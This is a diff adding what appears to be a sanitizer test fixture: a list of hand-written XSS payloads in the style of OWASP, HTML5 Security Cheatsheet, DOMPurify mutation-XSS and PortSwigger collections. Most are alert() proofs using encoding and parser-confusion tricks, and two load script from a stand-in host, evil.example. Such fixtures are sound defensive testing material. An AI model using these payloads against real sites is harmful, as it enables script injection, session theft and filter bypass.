@@ -1,0 +1,91 @@
+# XSS payload fixture. Format: source ::: payload. Tokens {TAB} {LF} {CR} {NUL} stand for the control characters.
+# The payloads are written by hand in the style of the public collections named as sources; they are not copied verbatim.
+OWASP XSS Filter Evasion Cheat Sheet ::: <script>alert('XSS')</script>
+OWASP XSS Filter Evasion Cheat Sheet ::: <script src=//evil.example/x.js></script>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC=javascript:alert('XSS')>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC=JaVaScRiPt:alert('XSS')>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC=x onerror=alert(1)>
+OWASP XSS Filter Evasion Cheat Sheet ::: <img src='x' onerror='alert(String.fromCharCode(88,83,83))'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC=&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC=&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC=&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC='jav{TAB}ascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC='jav&#x09;ascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC='jav&#x0A;ascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC='jav&#x0D;ascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC=' &#14;  javascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='javascript:alert(1)'>x</a>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='  javascript:alert(1)'>x</a>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='JAVASCRIPT:alert(1)'>x</a>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='java{LF}script:alert(1)'>x</a>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='&#x6A;avascript:alert(1)'>x</a>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='vbscript:msgbox(1)'>x</a>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='>x</a>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC='x' onmouseover='alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <BODY ONLOAD=alert('XSS')>
+OWASP XSS Filter Evasion Cheat Sheet ::: <BODY BACKGROUND='javascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <DIV STYLE='background-image:url(javascript:alert(1))'>x</DIV>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IFRAME SRC='javascript:alert(1)'></IFRAME>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IFRAME SRC=x onload=alert(1)></IFRAME>
+OWASP XSS Filter Evasion Cheat Sheet ::: <OBJECT DATA='javascript:alert(1)'></OBJECT>
+OWASP XSS Filter Evasion Cheat Sheet ::: <EMBED SRC='data:image/svg+xml;base64,PHN2Zz4='>
+OWASP XSS Filter Evasion Cheat Sheet ::: <LINK REL='stylesheet' HREF='javascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <META HTTP-EQUIV='refresh' CONTENT='0;url=javascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <STYLE>@import 'javascript:alert(1)';</STYLE>
+OWASP XSS Filter Evasion Cheat Sheet ::: <STYLE>li {list-style-image: url('javascript:alert(1)');}</STYLE><UL><LI>XSS</UL>
+OWASP XSS Filter Evasion Cheat Sheet ::: <TABLE BACKGROUND='javascript:alert(1)'><TR><TD>x</TD></TR></TABLE>
+OWASP XSS Filter Evasion Cheat Sheet ::: <INPUT TYPE='IMAGE' SRC='javascript:alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <FORM ACTION='javascript:alert(1)'><INPUT TYPE=submit></FORM>
+OWASP XSS Filter Evasion Cheat Sheet ::: <BUTTON FORMACTION='javascript:alert(1)'>x</BUTTON>
+OWASP XSS Filter Evasion Cheat Sheet ::: <<SCRIPT>alert('XSS');//<</SCRIPT>
+OWASP XSS Filter Evasion Cheat Sheet ::: <SCRIPT/XSS SRC='http://evil.example/x.js'></SCRIPT>
+OWASP XSS Filter Evasion Cheat Sheet ::: <SCR<SCRIPT>IPT>alert(1)</SCR</SCRIPT>IPT>
+OWASP XSS Filter Evasion Cheat Sheet ::: <scr{NUL}ipt>alert(1)</scr{NUL}ipt>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG SRC='x'{LF}onerror='alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <IMG/SRC='x'/onerror='alert(1)'>
+OWASP XSS Filter Evasion Cheat Sheet ::: <a href='javascript&colon;alert(1)'>x</a>
+HTML5 Security Cheatsheet ::: <svg onload=alert(1)>
+HTML5 Security Cheatsheet ::: <svg><script>alert(1)</script></svg>
+HTML5 Security Cheatsheet ::: <svg><a xlink:href='javascript:alert(1)'><text x='0' y='20'>x</text></a></svg>
+HTML5 Security Cheatsheet ::: <math><a xlink:href='javascript:alert(1)'>x</a></math>
+HTML5 Security Cheatsheet ::: <video><source onerror='alert(1)'></video>
+HTML5 Security Cheatsheet ::: <audio src=x onerror=alert(1)>
+HTML5 Security Cheatsheet ::: <details open ontoggle=alert(1)>
+HTML5 Security Cheatsheet ::: <input autofocus onfocus=alert(1)>
+HTML5 Security Cheatsheet ::: <select autofocus onfocus=alert(1)>
+HTML5 Security Cheatsheet ::: <textarea autofocus onfocus=alert(1)></textarea>
+HTML5 Security Cheatsheet ::: <marquee onstart=alert(1)>x</marquee>
+HTML5 Security Cheatsheet ::: <body onpageshow=alert(1)>
+HTML5 Security Cheatsheet ::: <isindex type=image src=1 onerror=alert(1)>
+HTML5 Security Cheatsheet ::: <form><button formaction='javascript:alert(1)'>x</button></form>
+HTML5 Security Cheatsheet ::: <object data='data:text/html,<script>alert(1)</script>'></object>
+DOMPurify mutation XSS class ::: <noscript><p title='</noscript><img src=x onerror=alert(1)>'></noscript>
+DOMPurify mutation XSS class ::: <math><mtext><table><mglyph><style><!--</style><img title='--&gt;&lt;img src=1 onerror=alert(1)&gt;'>
+DOMPurify mutation XSS class ::: <svg></p><style><a id='</style><img src=1 onerror=alert(1)>'>
+DOMPurify mutation XSS class ::: <form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
+DOMPurify mutation XSS class ::: <style><style/><img src=x onerror=alert(1)>
+DOMPurify mutation XSS class ::: <title><img src='</title><img src=x onerror=alert(1)>'>
+DOMPurify mutation XSS class ::: <textarea><img src='</textarea><img src=x onerror=alert(1)>'></textarea>
+DOMPurify mutation XSS class ::: <xmp><img src='</xmp><img src=x onerror=alert(1)>'></xmp>
+DOMPurify mutation XSS class ::: <template><script>alert(1)</script></template>
+DOMPurify mutation XSS class ::: <a href='x'><svg><style><a id='</style><img src=1 onerror=alert(1)>'></style></svg></a>
+DOMPurify mutation XSS class ::: <table><caption><svg><desc><style><a title='</style><img src onerror=alert(1)>'>
+HTML Living Standard parsing edge case ::: <!--[if gte IE 4]><script>alert(1)</script><![endif]-->
+HTML Living Standard parsing edge case ::: <!--><script>alert(1)</script>-->
+HTML Living Standard parsing edge case ::: <!----!><img src=x onerror=alert(1)>-->
+HTML Living Standard parsing edge case ::: <?xml version='1.0'?><script>alert(1)</script>
+HTML Living Standard parsing edge case ::: <![CDATA[<script>alert(1)</script>]]>
+HTML Living Standard parsing edge case ::: &lt;script&gt;alert(1)&lt;/script&gt;
+HTML Living Standard parsing edge case ::: <a href='&#106;avascript:alert(1)'>x</a>
+HTML Living Standard parsing edge case ::: <a href='javascript&#58;alert(1)'>x</a>
+HTML Living Standard parsing edge case ::: <a href='&#x0001;javascript:alert(1)'>x</a>
+PortSwigger XSS cheat sheet ::: <a href=javascript:alert(1)>x</a>
+PortSwigger XSS cheat sheet ::: <a href='x' onclick=alert(1)>x</a>
+PortSwigger XSS cheat sheet ::: <a href='x' ONCLICK=alert(1)>x</a>
+PortSwigger XSS cheat sheet ::: <p style='expression(alert(1))'>x</p>
+PortSwigger XSS cheat sheet ::: <p id=x onclick=alert(1)>x</p>
+PortSwigger XSS cheat sheet ::: <img src=x onerror=alert(1) onerror=alert(2)>
+PortSwigger XSS cheat sheet ::: <img src='x'onerror='alert(1)'>
+PortSwigger XSS cheat sheet ::: <div onclick='alert(1)' onmouseover='alert(2)'>x</div>
+PortSwigger XSS cheat sheet ::: <base href='javascript:alert(1)//'>
+PortSwigger XSS cheat sheet ::: <a href='x' target='_blank' rel='opener' onfocus='alert(1)'>x</a>
